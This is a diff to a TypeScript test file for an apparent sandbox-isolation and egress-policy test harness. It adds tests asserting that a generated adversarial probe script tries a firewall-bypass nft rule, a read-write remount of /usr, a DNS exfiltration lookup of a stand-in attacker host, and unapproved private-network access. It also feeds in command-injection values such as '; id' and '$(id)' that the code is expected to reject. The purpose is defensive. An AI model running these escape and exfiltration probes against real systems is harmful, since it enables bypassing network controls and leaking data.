@@ -5,11 +5,12 @@ import os from "node:os";
 import path from "node:path";
 import test from "node:test";
 import { promisify } from "node:util";
-import { analyzeSequenceLines, evaluateCpuCeiling, isValidIdleTimeoutBackstop } from "../assertions.js";
+import { analyzeSequenceLines, countCpusetCpus, evaluateCpuCeiling, expectedGuestVcpus, isValidIdleTimeoutBackstop } from "../assertions.js";
 import { PINNED_IMAGES } from "../constants.js";
 import { parseHostPort, renderCountersOnlyRuleset, renderEgressRuleset, runnerAssetPaths } from "../egress.js";
 import { classifyShardOutcome, validateRunSpecPolicy } from "../policy.js";
 import { runPreflight } from "../preflight.js";
+import { buildEgressAdversarialScript } from "../probes/isolation-and-egress.js";
 import { listAllSandboxesPaginated } from "../railway-api.js";
 import { computeSuiteStatus } from "../suite-status.js";
 import { EXIT_CODES, SPIKE_IDS } from "../types.js";
@@ -172,7 +173,29 @@ test("per-destination (ip, proto, port) tuple sets prevent IP x port cross-produ
 
   assert.deepEqual(parseHostPort("peer.railway.internal:8080", 80), { host: "peer.railway.internal", port: 8080 });
   assert.deepEqual(parseHostPort("peer.railway.internal", 80), { host: "peer.railway.internal", port: 80 });
+  assert.deepEqual(parseHostPort("10.156.228.250:8080", 80), { host: "10.156.228.250", port: 8080 });
   assert.throws(() => parseHostPort("peer:99999", 80), /Invalid port/);
+  assert.throws(() => parseHostPort("peer.internal; id", 80), /Invalid host/);
+});
+
+test("egress adversarial script uses installed python3/nft/unshare tools with progress heartbeats", () => {
+  const script = buildEgressAdversarialScript({
+    sshIp: "66.33.22.3",
+    backboardIp: "104.18.25.53",
+    unapprovedPrivate: { host: "q2-team-orchestrator.railway.internal", port: 8080 },
+    approvedPrivate: { host: "10.251.132.207", port: 18080 },
+  });
+  assert.doesNotMatch(script, /\bcurl\b/);
+  assert.doesNotMatch(script, /\biptables\b/);
+  assert.match(script, /python3 -c/);
+  assert.match(script, /echo "START \$name"/);
+  assert.match(script, /probe NFT_INSERT_ACCEPT nft insert rule inet qaas_egress output position 0 accept/);
+  assert.match(script, /probe MOUNT_REMOUNT_RW mount -o remount,rw \/usr/);
+  assert.match(script, /probe DNS_EXFIL_UNAPPROVED timeout 5 getent hosts exfil-attacker\.example/);
+  assert.match(script, /probe UNAPPROVED_PRIVATE_PEER http_code http:\/\/q2-team-orchestrator\.railway\.internal:8080\/ 5/);
+  assert.match(script, /probe APPROVED_PRIVATE_TARGET http_code http:\/\/10\.251\.132\.207:18080\/ 8/);
+  assert.throws(() => buildEgressAdversarialScript({ sshIp: "1.2.3.4; id" }), /Unsafe probe host/);
+  assert.throws(() => buildEgressAdversarialScript({ unapprovedPrivate: { host: "$(id).example", port: 80 } }), /Unsafe probe host/);
 });
 
 test("probe assertion helpers reject null/zero idle timeout, unlimited CPU quota, and sequence gaps", () => {
@@ -189,6 +212,19 @@ test("probe assertion helpers reject null/zero idle timeout, unlimited CPU quota
   assert.equal(evaluateCpuCeiling({ cfsQuotaUs: "-1", cfsPeriodUs: "100000" }, 0.5).ok, false);
   assert.equal(evaluateCpuCeiling({ cfsQuotaUs: "50000", cfsPeriodUs: "100000" }, 0.5).ok, true);
   assert.equal(evaluateCpuCeiling({}, 0.5).ok, false);
+
+  assert.equal(countCpusetCpus("0"), 1);
+  assert.equal(countCpusetCpus("0-1"), 2);
+  assert.equal(countCpusetCpus("0,2-4"), 4);
+  assert.equal(countCpusetCpus(""), null);
+  assert.equal(countCpusetCpus("3-1"), null);
+  assert.equal(countCpusetCpus("0;id"), null);
+  assert.equal(expectedGuestVcpus(0.5), 1);
+  assert.equal(expectedGuestVcpus(2), 2);
+  assert.equal(evaluateCpuCeiling({ cpuMax: "max 100000", hypervisorEnforced: true, guestVisibleVcpus: 1 }, 0.5).ok, true);
+  assert.equal(evaluateCpuCeiling({ cpuMax: "max 100000", hypervisorEnforced: false, guestVisibleVcpus: 1 }, 0.5).ok, false);
+  assert.equal(evaluateCpuCeiling({ cpuMax: "max 100000", hypervisorEnforced: true, guestVisibleVcpus: 2 }, 0.5).ok, false);
+  assert.equal(evaluateCpuCeiling({ cpuMax: "100000 100000", hypervisorEnforced: true, guestVisibleVcpus: 1 }, 0.5).ok, false);
 
   const line = (i: number) => `${String(i).padStart(8, "0")}:` + "B".repeat(56);
   const complete = Array.from({ length: 10 }, (_, i) => line(i)).join("\n") + "\n";
